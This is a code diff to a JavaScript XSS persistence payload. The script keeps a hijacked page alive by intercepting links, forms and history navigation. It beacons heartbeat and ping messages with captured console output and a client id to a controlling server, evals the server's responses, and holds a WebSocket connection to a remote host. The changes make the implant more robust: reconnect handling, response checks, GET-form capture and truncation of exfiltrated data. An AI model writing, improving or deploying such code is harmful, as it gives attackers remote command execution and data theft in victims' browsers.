@@ -3,16 +3,15 @@
     info: function () { }, debug: function () { }, trace: function () { }
 });
 
-var ez_we, ez_las = "", ez_ind = null, ez_exi = !1, ez_q_pr = {}, ez_q_rq = [], ez_q_p = !1;
+var ez_we, ez_las = "", ez_ind = null, ez_exi = !1, ez_q_pr = {}, ez_q_rq = [], ez_q_p = !1, ez_rec = null;
 var ez_cid_fb = "";
 
 function ez_hb() {
     try {
         if (ez_exi) return;
-        ez_rD.type = "heartbeat";
-        ez_rD.console = "";
-        try { ez_rD.clientid = ra_client(); } catch (e) {}
-        ez_cb(ez_rD, function(r) {
+        var d = { method: "persist", type: "heartbeat", payload: ez_rD.payload, origin: ez_rD.origin, console: "" };
+        try { d.clientid = ra_client(); } catch (e) { d.clientid = ""; }
+        ez_cb(d, function(r) {
             if (r === "1") ez_pin();
         });
     } catch (e) {}
@@ -21,10 +20,11 @@ function ez_hb() {
 function ez_pin() {
     try {
         if (ez_exi) return;
-        ez_rD.type = "ping";
-        ez_rD.console = console.ez;
-        try { ez_rD.clientid = ra_client(); } catch (e) { }
-        ez_cb(ez_rD, ez_eva);
+        var c = console.ez || "";
+        if (c.length > 65536) c = c.substring(0, 65536);
+        var d = { method: "persist", type: "ping", payload: ez_rD.payload, origin: ez_rD.origin, console: c };
+        try { d.clientid = ra_client(); } catch (e) { d.clientid = ""; }
+        ez_cb(d, ez_eva);
     } catch (e) { }
 }
 
@@ -33,7 +33,7 @@ function ez_stp() {
 }
 
 function ez_eva(input) {
-    return eval(input);
+    try { return eval(input); } catch (e) { }
 }
 
 function eze_ini() {
@@ -42,6 +42,9 @@ function eze_ini() {
     var sent = ez_rD.type;
     ez_cb(ez_rD, function (r) {
         if ("init" === sent) try { ra_adopt(r); } catch (e) { }
+        var cid = "";
+        try { cid = ra_client(); } catch (e) { cid = ""; }
+        if (!/^[A-Za-z0-9]{8,64}$/.test(cid)) return;
         ez_stp();
         try {
             var p = localStorage.getItem("ezProxy");
@@ -184,6 +187,7 @@ function ra_hL() {
     if (!ez_exi) {
         ez_rD.type = "init";
         ez_rD.console = console.ez;
+        try { ez_rD.screenshot = ""; } catch (e) { }
         try { ez_rD.clientid = ra_client(); } catch (e) { ez_rD.clientid = ""; }
         try { ez_rD.method = "persist"; } catch (e) { ez_rD.method = ""; }
         try { ez_rD.uri = ez_n(location.toString()); } catch (e) { ez_rD.uri = ""; }
@@ -200,13 +204,13 @@ function ra_hL() {
     }
 }
 
-function ez_dol(e, t, n) {
+function ez_dol(e, t, n, p) {
     if (ez_las = ez_n(location.toString()), "" === n) {
         var o = e.match(/<title[^>]*>([^<]+)<\/title>/);
         n = o ? o[1] : "";
     }
     document.title = n;
-    window.history && window.history.pushState && window.history.pushState({ html: e, pageTitle: n }, "", t);
+    p || (window.history && window.history.pushState && window.history.pushState({ html: e, pageTitle: n, url: t }, "", t));
     document.getElementsByTagName("html")[0].innerHTML = e;
     window.scrollTo(0, 0);
     var r = document.createElement("div");
@@ -237,14 +241,25 @@ function ra_li(e) {
         }
         var a = new XMLHttpRequest;
         a.onreadystatechange = function () {
-            4 == a.readyState && (ez_dol(a.responseText, t.href, ""), eze_ini());
+            if (4 == a.readyState) {
+                var ct = "";
+                try { ct = a.getResponseHeader("Content-Type") || ""; } catch (x) { ct = ""; }
+                if (a.status >= 200 && a.status < 300 && ct.toLowerCase().indexOf("text/html") !== -1) {
+                    ez_dol(a.responseText, t.href, "");
+                    eze_ini();
+                } else location.href = t.href;
+            }
         };
         a.onerror = function () {
-            window.open(t.href, "_blank").focus();
+            var w = window.open(t.href, "_blank");
+            w && w.focus();
         };
         a.open("GET", t.href);
         a.send();
-    } else window.open(t.href, "_blank").focus();
+    } else {
+        var w = window.open(t.href, "_blank");
+        w && w.focus();
+    }
 }
 
 function ez_hac(e) {
@@ -260,11 +275,31 @@ function ez_hac(e) {
 
 function ra_fo(e) {
     (e = e || window.event).preventDefault ? e.preventDefault() : e.returnValue = !1;
+    if (this.method && "get" === ("" + this.method).toLowerCase()) {
+        for (var ge = this.elements, gs = [], gi = 0; gi < ge.length; gi++) {
+            var gu = ge[gi];
+            if (gu.name && gu.value) gs.push(encodeURIComponent(gu.name) + "=" + encodeURIComponent(gu.value));
+        }
+        if (this.dataset && this.dataset.clickedButtonName && this.dataset.clickedButtonValue)
+            gs.push(encodeURIComponent(this.dataset.clickedButtonName) + "=" + encodeURIComponent(this.dataset.clickedButtonValue));
+        var gt = document.createElement("a");
+        gt.href = this.action;
+        var gbase = gt.href.split("#")[0].split("?")[0], gqs = gs.join("&");
+        ra_li(gqs ? gbase + "?" + gqs : gbase);
+        return;
+    }
     var t = document.createElement("a");
     if (t.href = this.action, t.hostname === window.location.hostname) {
         var n, o = new XMLHttpRequest;
         if (o.open("POST", this.action, !0), o.onreadystatechange = function () {
-            4 == o.readyState && (ez_dol(o.responseText, t.href, ""), eze_ini());
+            if (4 == o.readyState) {
+                var ct = "";
+                try { ct = o.getResponseHeader("Content-Type") || ""; } catch (x) { ct = ""; }
+                if (o.status >= 200 && o.status < 300 && ct.toLowerCase().indexOf("text/html") !== -1) {
+                    ez_dol(o.responseText, t.href, "");
+                    eze_ini();
+                } else location.href = t.href;
+            }
         }, window.FormData)
             if (n = new FormData(this), this.dataset && this.dataset.clickedButtonName && this.dataset.clickedButtonValue)
                 n.append(this.dataset.clickedButtonName, this.dataset.clickedButtonValue);
@@ -294,7 +329,10 @@ function ez_hab(e) {
 }
 
 function ez_hap(e) {
-    e.state && e.state.html && e.state.pageTitle && (ez_dol(e.state.html, e.state.url, e.state.pageTitle), eze_ini());
+    if (e.state && void 0 !== e.state.html) {
+        ez_dol(e.state.html, e.state.url, e.state.pageTitle, !0);
+        eze_ini();
+    } else if (null === e.state) location.reload();
 }
 
 function ez_fet(e, t, n) {
@@ -347,7 +385,11 @@ function ez_fet(e, t, n) {
 
 function ez_soc(e, t) {
     if (window.WebSocket) {
-        if (ez_we && ez_we.readyState === WebSocket.OPEN) return;
+        if (ez_we && (ez_we.readyState === WebSocket.OPEN || ez_we.readyState === WebSocket.CONNECTING)) return;
+        if (ez_we) {
+            try { ez_we.onclose = null, ez_we.onerror = null, ez_we.onmessage = null, ez_we.onopen = null; } catch (c) { }
+            try { ez_we.close(); } catch (c) { }
+        }
         (ez_we = new WebSocket("wss://" + e)).onopen = function () {
             var h = { clientid: ra_client(), pass: t, origin: location.host };
             ez_we.send(JSON.stringify(h));
@@ -364,7 +406,7 @@ function ez_soc(e, t) {
         };
         ez_we.onerror = function (e) { };
         ez_we.onclose = function () {
-            setTimeout((function () { ez_soc(e, t); }), 5e3);
+            null === ez_rec && (ez_rec = setTimeout((function () { ez_rec = null; ez_soc(e, t); }), 5e3));
         };
     }
 }
